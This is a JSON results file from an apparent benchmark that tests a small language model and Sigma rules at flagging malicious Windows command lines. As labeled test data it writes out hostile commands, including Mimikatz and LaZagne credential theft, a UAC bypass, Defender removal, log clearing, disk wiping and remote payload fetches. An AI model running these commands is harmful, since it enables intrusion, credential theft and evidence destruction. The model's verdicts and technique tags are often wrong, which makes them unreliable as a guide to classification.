@@ -1,0 +1,1790 @@
+{
+ "set": "dev",
+ "attempt": 1,
+ "plan": "docs/P9_COMMAND_LINE_PLAN.md",
+ "run_at": "2026-12-23T18:50:28+00:00",
+ "model": "qwen2.5:7b",
+ "model_digest": "845dbda0ea48ed749caafd9e6037047aa19acfcfd82e704d7ca97d631a0b697e",
+ "prompt_version": "cmdline-1.0",
+ "prompt_sha256": "9b1b5d4e47c8883c767ecf4359ea15e1cec3e4db999dc6577c38860591224566",
+ "rules_commit": "552f3fee420ef232a8e5790c4fae591847e32347",
+ "summary": {
+  "malicious": 40,
+  "benign": 40,
+  "rules_recall": 50.0,
+  "combined_recall": 62.5,
+  "ai_only_recall": 40.0,
+  "rules_false_alarms": 25.0,
+  "combined_false_alarms": 35.0,
+  "ai_only_false_alarms": 20.0,
+  "extra_catches": 5,
+  "lost_catches": 0,
+  "mcnemar_p": 0.03125,
+  "median_seconds": 12.703,
+  "status_counts": {
+   "answered": 63,
+   "refused": 17,
+   "gate_blocked": 0,
+   "error": 0
+  },
+  "recall_gain_points": 12.5,
+  "added_false_alarm_points": 10.0,
+  "pass_marks": {
+   "1_more_detections": true,
+   "2_few_false_alarms": false,
+   "3_safe_output": true,
+   "4_speed": true
+  },
+  "passed": false
+ },
+ "rows": [
+  {
+   "id": "dev-b019",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 15.344,
+    "model_input": "bcdedit /enum"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m023",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "reason not found in the command line",
+    "seconds": 14.375,
+    "model_input": "powershell.exe -Command \"Get-ChildItem \\\"C:\\ProgramData\\Tools\\pkg_timestomp.txt\\\" | % { $_.CreationTime = \\\"01/01/1970 00:00:00\\\" }\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m029",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Execution Of Non-Existing File",
+     "author": "Max Altgelt (Nextron Systems)",
+     "id": "71158e3f-df67-472b-930e-7d287acaa3e1"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.5,
+    "model_input": "\"%programfiles%/WinRAR/Rar.exe\" a -r %USERPROFILE%\\pkg-data.rar %USERPROFILE%\\*.txt"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m001",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Bypass UAC via CMSTP",
+     "author": "E.M. Anhaus (originally from Atomic Blue Detections, Endgame), oscd.community",
+     "id": "e66779cc-383e-4224-a3a4-267eeb585c40"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1059.001"
+    ],
+    "reasons": [
+     "cmstp.exe /s \"C:\\ProgramData\\Tools\\pkg_uacbypass.inf\" /au"
+    ],
+    "detail": null,
+    "seconds": 16.047,
+    "model_input": "cmstp.exe /s \"C:\\ProgramData\\Tools\\pkg_uacbypass.inf\" /au"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m004",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Potential Regsvr32 Commandline Flag Anomaly",
+     "author": "Florian Roth (Nextron Systems)",
+     "id": "b236190c-1c61-41e9-84b3-3fe03f6d76b0"
+    },
+    {
+     "title": "Regsvr32 Execution From Potential Suspicious Location",
+     "author": "Florian Roth (Nextron Systems), Nasreddine Bencherchali (Nextron Systems)",
+     "id": "9525dc73-0327-438c-8c04-13c0e037e9da"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1059.001"
+    ],
+    "reasons": [
+     "/u",
+     "RegSvr32.sct"
+    ],
+    "detail": null,
+    "seconds": 14.312,
+    "model_input": "C:\\Windows\\system32\\regsvr32.exe /s /u [USER_1]\"C:\\ProgramData\\Tools\\RegSvr32.sct\" scrobj.dll"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m018",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "technique not in the allowed list",
+    "seconds": 12.75,
+    "model_input": "powershell.exe -Command \"Remove-Item (Get-PSReadlineOption).HistorySavePath\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b004",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Forfiles Command Execution",
+     "author": "Tim Rauch, Elastic, E.M. Anhaus (originally from Atomic Blue Detections, Endgame), oscd.community",
+     "id": "9aa5106d-bce3-4b13-86df-3a20f1d5cf0b"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.437,
+    "model_input": "forfiles /p C:\\Logs /s /m *.log /d -30 /c \"cmd /c del @path\""
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b032",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "reason not found in the command line",
+    "seconds": 15.516,
+    "model_input": "notepad.exe C:\\Windows\\System32\\drivers\\etc\\hosts"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b036",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.406,
+    "model_input": "dotnet build D:\\src\\Billing\\Billing.sln -c Release"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m033",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Psexec Execution",
+     "author": "omkar72",
+     "id": "730fc21b-eaff-474b-ad23-90fd265d4988"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1059.001"
+    ],
+    "reasons": [
+     "-s %COMSPEC% /c whoami"
+    ],
+    "detail": null,
+    "seconds": 13.36,
+    "model_input": "\"C:\\ProgramData\\Tools\\PsExec.exe\" -accepteula -s %COMSPEC% /c whoami"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m031",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Regsvr32 Execution From Potential Suspicious Location",
+     "author": "Florian Roth (Nextron Systems), Nasreddine Bencherchali (Nextron Systems)",
+     "id": "9525dc73-0327-438c-8c04-13c0e037e9da"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1059.001"
+    ],
+    "reasons": [
+     "regsvr32.exe",
+     "C:\\ProgramData\\Tools\\GTSIPProvider.dll"
+    ],
+    "detail": null,
+    "seconds": 15.172,
+    "model_input": "regsvr32.exe C:\\ProgramData\\Tools\\GTSIPProvider.dll"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b034",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.86,
+    "model_input": "UsoClient StartScan"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m036",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "HackTool - Mimikatz Execution",
+     "author": "Teymur Kheirkhabarov, oscd.community, David ANDRE (additional keywords), Tim Shelton",
+     "id": "a642964e-bead-4bed-8910-1bb4d63e3b4d"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1003.004",
+     "T1005"
+    ],
+    "reasons": [
+     "kerberos[IP_1]ptt None"
+    ],
+    "detail": null,
+    "seconds": 14.844,
+    "model_input": "\"C:\\ProgramData\\Tools\\bin\\x64\\mimikatz.exe\" \"kerberos[IP_1]ptt None\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m007",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1003"
+    ],
+    "reasons": [
+     "browsers"
+    ],
+    "detail": null,
+    "seconds": 10.797,
+    "model_input": "\"C:\\ProgramData\\Tools\\LaZagne.exe\" browsers"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b010",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Rundll32 UNC Path Execution",
+     "author": "Nasreddine Bencherchali (Nextron Systems)",
+     "id": "5cdb711b-5740-4fb2-ba88-f7945027afac"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1059.001"
+    ],
+    "reasons": [
+     "rundll32.exe",
+     "/in",
+     "\\[HOST_1]\\Floor2-Color"
+    ],
+    "detail": null,
+    "seconds": 21.141,
+    "model_input": "rundll32.exe printui.dll,PrintUIEntry /in /n \\\\[HOST_1]\\Floor2-Color"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b007",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.844,
+    "model_input": "python -m pip install --upgrade pip"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m008",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1059.001"
+    ],
+    "reasons": [
+     "-EncodedCommandParamVariation E",
+     "-Execute",
+     "-ErrorAction Stop"
+    ],
+    "detail": null,
+    "seconds": 19.625,
+    "model_input": "powershell.exe -Command \"Out-ATHPowerShellCommandLineParameter -CommandLineSwitchType Hyphen -EncodedCommandParamVariation E -Execute -ErrorAction Stop\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b031",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "New Network Trace Capture Started Via Netsh.EXE",
+     "author": "Kutepov Anton, oscd.community",
+     "id": "d3c3861d-c504-4c77-ba55-224ba82d0118"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 10.687,
+    "model_input": "netsh trace start capture=yes tracefile=D:\\Traces\\net.etl maxsize=512"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b039",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "WMIC Remote Command Execution",
+     "author": "frack113, Nasreddine Bencherchali (Nextron Systems)",
+     "id": "7773b877-5abb-4a3e-b9c9-fd0369b59b00"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1018"
+    ],
+    "reasons": [
+     "wmic /node:app01.corp.example.com os get lastbootuptime"
+    ],
+    "detail": null,
+    "seconds": 16.969,
+    "model_input": "wmic /node:app01.corp.example.com os get lastbootuptime"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m022",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 9.985,
+    "model_input": "Dism /online /Disable-Feature /FeatureName:Windows-Defender /Remove /NoRestart /quiet"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m034",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "technique not in the allowed list",
+    "seconds": 19.156,
+    "model_input": "cmd.exe /c echo \"\" | \"C:\\ProgramData\\Tools\\plink.exe\" -batch \"update.local\" -ssh -l root -pw \"password\" \"esxcli system welcomemsg set -m 'RANSOMWARE-NOTIFICATION'\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b008",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "New Root Certificate Installed Via Certutil.EXE",
+     "author": "oscd.community, @redcanary, Zach Stanford @svch0st",
+     "id": "d2125259-ddea-4c1c-9c22-977eb5b29cf0"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1136"
+    ],
+    "reasons": [
+     "certutil -addstore Root C:\\Certs\\corp-root-ca.cer"
+    ],
+    "detail": null,
+    "seconds": 12.922,
+    "model_input": "certutil -addstore Root C:\\Certs\\corp-root-ca.cer"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m017",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "HackTool - Mimikatz Execution",
+     "author": "Teymur Kheirkhabarov, oscd.community, David ANDRE (additional keywords), Tim Shelton",
+     "id": "a642964e-bead-4bed-8910-1bb4d63e3b4d"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1003"
+    ],
+    "reasons": [
+     "crypto[IP_1]rtificates",
+     "/systemstore:local_machine",
+     "/store:my"
+    ],
+    "detail": null,
+    "seconds": 15.359,
+    "model_input": "\"C:\\ProgramData\\Tools\\x64\\mimikatz.exe\" \"crypto[IP_1]rtificates /systemstore:local_machine /store:my /export\"  exit"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m032",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.031,
+    "model_input": "powershell.exe -Command \"Unblock-File -Path $env:tmp\\ReadMe.md\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m024",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Remote CHM File Download/Execution Via HH.EXE",
+     "author": "Nasreddine Bencherchali (Nextron Systems)",
+     "id": "f57c58b3-ee69-4ef5-9041-455bf39aaa89"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "technique not in the allowed list",
+    "seconds": 11.047,
+    "model_input": "hh.exe https://[HOST_1]/pkg.chm"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b029",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.609,
+    "model_input": "wbadmin start backup -backupTarget:E: -include:C: -allCritical -quiet"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m013",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Deleted Data Overwritten Via Cipher.EXE",
+     "author": "frack113",
+     "id": "4b046706-5789-4673-b111-66f25fe99534"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 6.875,
+    "model_input": "cipher.exe /w:C:"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b018",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.859,
+    "model_input": "tracert intranet.corp.example.com"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b026",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1059.001"
+    ],
+    "reasons": [
+     "-WindowStyle Hidden",
+     "-File C:\\Scripts\\Signed\\Sync-Calendars.ps1"
+    ],
+    "detail": null,
+    "seconds": 15.031,
+    "model_input": "powershell.exe -WindowStyle Hidden -File C:\\Scripts\\Signed\\Sync-Calendars.ps1"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b024",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Suspicious Group And Account Reconnaissance Activity Using Net.EXE",
+     "author": "Florian Roth (Nextron Systems), omkar72, @svch0st, Nasreddine Bencherchali (Nextron Systems)",
+     "id": "d95de845-b83c-4a9a-8a6a-4fc802ebf6c0"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.297,
+    "model_input": "net localgroup Administrators"
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m035",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 7.828,
+    "model_input": "wevtutil cl System"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b001",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 8.093,
+    "model_input": "winget install --id Git.Git -e --source winget"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m025",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Msxsl.EXE Execution",
+     "author": "Timur Zinniatullin, oscd.community",
+     "id": "9e50a8b3-dd05-4eb8-9153-bdb6b79d50b0"
+    },
+    {
+     "title": "Remote XSL Execution Via Msxsl.EXE",
+     "author": "Swachchhanda Shrawan Poudel",
+     "id": "75d0a94e-6252-448d-a7be-d953dff527bb"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "technique not in the allowed list",
+    "seconds": 22.235,
+    "model_input": "\"C:\\ProgramData\\Tools\\msxsl.exe\" \"https://[HOST_1]/msxslxmlfile.xml\" \"https://[HOST_1]/msxslscript.xsl\""
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b020",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 11.844,
+    "model_input": "defrag C: /O"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b002",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 10.75,
+    "model_input": "query user /server:termsrv01"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m026",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "technique not in the allowed list",
+    "seconds": 13.218,
+    "model_input": "\"C:\\ProgramData\\Tools\\build\\namedpipes_executor.exe\" --pipe 5"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m005",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1059.001"
+    ],
+    "reasons": [
+     "-Command \"$C:\\ProgramData\\Tools\\x64\\NtQueueApcThreadEx.exe -debug\""
+    ],
+    "detail": null,
+    "seconds": 23.844,
+    "model_input": "powershell.exe -Command \"$C:\\ProgramData\\Tools\\x64\\NtQueueApcThreadEx.exe -debug\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m012",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "reason not found in the command line",
+    "seconds": 20.922,
+    "model_input": "powershell.exe -Command \"New-NetFirewallRule -DisplayName \\\"pkg_Signal_Knock_Rule\\\" -Direction Inbound -Protocol TCP -LocalPort 31337 -Action Allow -Description \\\"Simulated traffic signaling trigger rule\\\"; Write-Host \\\"[+] Simulated port knocking signal rule created.\\\"\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-b021",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 10.625,
+    "model_input": "pathping [IP_1]"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m014",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1059.001"
+    ],
+    "reasons": [
+     "reg add",
+     "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\\AddIns\\TestDVCPlugin",
+     "C:\\Windows\\System32\\amsi.dll"
+    ],
+    "detail": null,
+    "seconds": 21.657,
+    "model_input": "reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\\AddIns\\TestDVCPlugin\" /v Path /t REG_SZ /d \"C:\\Windows\\System32\\amsi.dll\" /f"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b014",
+   "label": "benign",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 9.313,
+    "model_input": "nslookup fileserver01.corp.example.com"
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m020",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Suspicious Msiexec Quiet Install From Remote Location",
+     "author": "Nasreddine Bencherchali (Nextron Systems)",
+     "id": "8150732a-0c9d-4a99-82b9-9efb9b90c40c"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "technique not in the allowed list",
+    "seconds": 19.641,
+    "model_input": "c:\\windows\\system32\\msiexec.exe /q /i \"https://[HOST_1]/pkg_JScript.msi\""
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-b015",
+   "label": "benign",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Usage Of Web Request Commands And Cmdlets",
+     "author": "James Pemberton / @4A616D6573, Endgame, JHasenbusch, oscd.community, Austin Songer @austinsonger",
+     "id": "9fc51a3c-81b3-4fa7-b35f-7c02cf10fd2d"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1133"
+    ],
+    "reasons": [
+     "Invoke-WebRequest -Uri https://[HOST_1]/tools/inventory.zip -OutFile D:\\Tools\\inventory.zip"
+    ],
+    "detail": null,
+    "seconds": 20.375,
+    "model_input": "powershell.exe -Command \"Invoke-WebRequest -Uri https://[HOST_1]/tools/inventory.zip -OutFile D:\\Tools\\inventory.zip\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m016",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "HackTool - Mimikatz Execution",
+     "author": "Teymur Kheirkhabarov, oscd.community, David ANDRE (additional keywords), Tim Shelton",
+     "id": "a642964e-bead-4bed-8910-1bb4d63e3b4d"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "technique not in the allowed list",
+    "seconds": 19.89,
+    "model_input": "powershell.exe -Command \"& \\\"C:\\ExternalPayloads\\Mimikatz\\x64\\mimikatz.exe\\\" \\\"privileg[IP_1]ug\\\" \\\"mis[IP_2]skeleton\\\" \\\"exit\\\"\""
+   },
+   "ai_flag": false,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m040",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Suspicious GUP Usage",
+     "author": "Florian Roth (Nextron Systems)",
+     "id": "0a4f6091-223b-41f6-8743-f322ec84930b"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1059.001"
+    ],
+    "reasons": [
+     "C:\\ProgramData\\Tools\\GUP.exe"
+    ],
+    "detail": null,
+    "seconds": 16.984,
+    "model_input": "\"C:\\ProgramData\\Tools\\GUP.exe\""
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m030",
+   "label": "malicious",
+   "rules_flag": true,
+   "rules": [
+    {
+     "title": "Suspicious Manipulation Of Default Accounts Via Net.EXE",
+     "author": "Nasreddine Bencherchali (Nextron Systems)",
+     "id": "5b768e71-86f2-4879-b448-81061cbae951"
+    }
+   ],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "suspicious",
+    "techniques": [
+     "T1078"
+    ],
+    "reasons": [
+     "net user guest /active:yes"
+    ],
+    "detail": null,
+    "seconds": 13.859,
+    "model_input": "net user guest /active:yes"
+   },
+   "ai_flag": true,
+   "combined_flag": true
+  },
+  {
+   "id": "dev-m010",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "answered",
+    "verdict": "not_suspicious",
+    "techniques": [],
+    "reasons": [],
+    "detail": null,
+    "seconds": 11.0,
+    "model_input": "powershell.exe -Command \"C:\\Windows\\System32\\inetsrv\\appcmd.exe set config \\\"Default Web Site\\\" /section:httplogging /dontLog:true\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m011",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
+    "reasons": [],
+    "detail": "technique not in the allowed list",
+    "seconds": 21.187,
+    "model_input": "wscript \"C:\\ProgramData\\Tools\\sys_info.js\""
+   },
+   "ai_flag": false,
+   "combined_flag": false
+  },
+  {
+   "id": "dev-m009",
+   "label": "malicious",
+   "rules_flag": false,
+   "rules": [],
+   "ai": {
+    "prompt_version": "cmdline-1.0",
+    "status": "refused",
+    "verdict": null,
+    "techniques": [],
